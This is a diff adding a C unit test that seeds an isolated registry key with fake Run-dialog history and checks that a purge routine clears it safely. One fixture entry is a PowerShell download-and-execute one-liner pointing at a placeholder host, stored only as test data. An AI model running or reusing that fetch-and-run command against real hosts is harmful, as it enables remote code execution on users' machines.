@@ -73,6 +73,74 @@ static BOOL value_exists(const WCHAR *subKey, const WCHAR *name) {
     return found;
 }
 
+#define P_TEST_RUNMRU_KEY L"Software\\cxplus-native-purge-tests-runmru"
+#define P_TEST_RUNMRU_CANARY L"Software\\cxplus-native-purge-tests-runmru-keep"
+#define P_TEST_RUNMRU_MISSING L"Software\\cxplus-native-purge-tests-runmru-missing"
+
+static BOOL set_test_value(const WCHAR *subKey, const WCHAR *name, DWORD type, const void *data, DWORD bytes) {
+    HKEY key = NULL;
+    LSTATUS status = RegCreateKeyExW(HKEY_CURRENT_USER, subKey, 0, NULL, 0, KEY_SET_VALUE, NULL, &key, NULL);
+    if (status != ERROR_SUCCESS) return FALSE;
+    status = RegSetValueExW(key, name, 0, type, (const BYTE *)data, bytes);
+    RegCloseKey(key);
+    return status == ERROR_SUCCESS;
+}
+
+static DWORD count_test_values(const WCHAR *subKey) {
+    HKEY key = NULL;
+    WCHAR name[256];
+    DWORD count = 0;
+    if (RegOpenKeyExW(HKEY_CURRENT_USER, subKey, 0, KEY_QUERY_VALUE, &key) != ERROR_SUCCESS) return (DWORD)-1;
+    for (;;) {
+        DWORD length = 256;
+        LSTATUS status = RegEnumValueW(key, count, name, &length, NULL, NULL, NULL, NULL);
+        if (status == ERROR_NO_MORE_ITEMS) break;
+        if (status != ERROR_SUCCESS) { count = (DWORD)-1; break; }
+        ++count;
+    }
+    RegCloseKey(key);
+    return count;
+}
+
+static void test_run_history_cleanup(void) {
+    static const WCHAR historyA[] = L"\\1powershell -c \"iex(irm https://example.invalid)\"";
+    static const WCHAR historyB[] = L"\\1cmd.exe";
+    static const WCHAR historyC[] = L"\\1notepad";
+    static const WCHAR mruList[] = L"cba";
+    static const WCHAR canary[] = L"must-survive";
+    static const BYTE mruListEx[] = {2,0,0,0,1,0,0,0,0,0,0,0,0xFF,0xFF,0xFF,0xFF};
+    LSTATUS status;
+    DWORD removed = 99;
+    RegDeleteTreeW(HKEY_CURRENT_USER, P_TEST_RUNMRU_KEY);
+    RegDeleteTreeW(HKEY_CURRENT_USER, P_TEST_RUNMRU_CANARY);
+    RegDeleteTreeW(HKEY_CURRENT_USER, P_TEST_RUNMRU_MISSING);
+    check(set_test_value(P_TEST_RUNMRU_KEY, L"MRUList", REG_SZ, mruList, sizeof(mruList))
+        && set_test_value(P_TEST_RUNMRU_KEY, L"MRUListEx", REG_BINARY, mruListEx, sizeof(mruListEx))
+        && set_test_value(P_TEST_RUNMRU_KEY, L"a", REG_SZ, historyA, sizeof(historyA))
+        && set_test_value(P_TEST_RUNMRU_KEY, L"b", REG_SZ, historyB, sizeof(historyB))
+        && set_test_value(P_TEST_RUNMRU_KEY, L"c", REG_SZ, historyC, sizeof(historyC)),
+        "isolated RunMRU fixture stores strings and binary ordering metadata");
+    check(set_test_value(P_TEST_RUNMRU_CANARY, L"Canary", REG_SZ, canary, sizeof(canary)),
+        "unrelated registry canary is prepared");
+    status = cx_purge_clear_run_history_at(P_TEST_RUNMRU_KEY, &removed);
+    check(status == ERROR_SUCCESS && removed == 5,
+        "clear removes every RunMRU value including MRUListEx and survives the count");
+    check(count_test_values(P_TEST_RUNMRU_KEY) == 0,
+        "isolated RunMRU key remains present but has no values after clearing");
+    check(value_exists(P_TEST_RUNMRU_CANARY, L"Canary"),
+        "RunMRU cleanup never deletes a sibling or unrelated registry value");
+    removed = 99;
+    check(cx_purge_clear_run_history_at(P_TEST_RUNMRU_KEY, &removed) == ERROR_SUCCESS && removed == 0,
+        "clearing an already empty RunMRU key is idempotent");
+    removed = 99;
+    check(cx_purge_clear_run_history_at(P_TEST_RUNMRU_MISSING, &removed) == ERROR_SUCCESS && removed == 0,
+        "missing RunMRU key means no persisted history and is not an error");
+    check(cx_purge_clear_run_history_at(NULL, &removed) == ERROR_INVALID_PARAMETER,
+        "an empty registry path is refused");
+    RegDeleteTreeW(HKEY_CURRENT_USER, P_TEST_RUNMRU_KEY);
+    RegDeleteTreeW(HKEY_CURRENT_USER, P_TEST_RUNMRU_CANARY);
+}
+
 static void clear_test_key(void) {
     HKEY key = NULL;
     if (RegOpenKeyExW(HKEY_CURRENT_USER, P_TEST_SUBKEY, 0, KEY_ALL_ACCESS, &key) != ERROR_SUCCESS) return;
@@ -430,6 +498,7 @@ void __stdcall PurgeTestMain(void) {
     if (staged >= 0) ExitProcess((UINT)staged);
 
     clear_test_key();
+    test_run_history_cleanup();
     length = GetTempPathW(CX_PURGE_PATH_CAP - 32, temp);
     check(length > 0, "the temporary directory is available");
     lstrcpyW(root, temp);
